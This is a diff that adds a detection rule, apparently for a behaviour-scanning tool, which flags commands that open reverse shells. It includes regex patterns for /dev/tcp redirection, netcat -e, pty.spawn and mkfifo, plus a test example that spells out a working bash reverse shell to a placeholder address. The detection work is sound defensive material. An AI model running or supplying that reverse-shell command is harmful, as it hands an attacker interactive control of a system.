@@ -1,0 +1,28 @@
+# VD-EXEC-004 -- Runs a reverse-shell style command
+# Format: docs/rule-standard.md
+
+id = "VD-EXEC-004"
+name = "reverse-shell-pattern"
+title = "Runs a reverse-shell style command"
+category = "execution"
+severity = "critical"
+description = """
+A launched command line contains reverse-shell idioms: /dev/tcp redirection, interactive
+shells, netcat -e, pty.spawn, mkfifo pipes.
+"""
+rationale = """
+Reverse shells hand an attacker an interactive session on the machine.
+"""
+references = ["https://attack.mitre.org/techniques/T1059/004/"]
+
+[match]
+kinds = ["exec"]
+argv_regex = ['/dev/(tcp|udp)/', '\b(ba|z|da)?sh\s+-i\b', '\bnc(at)?\b.*\s-[ce]\s', 'pty\.spawn', '\bmkfifo\b', 'socket\.socket\(.*dup2']
+
+[[examples]]
+behavior = "exec import /bin/bash | bash -c 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'"
+expect = true
+
+[[examples]]
+behavior = "exec import /bin/sh | sh -c 'ls -i'"
+expect = false
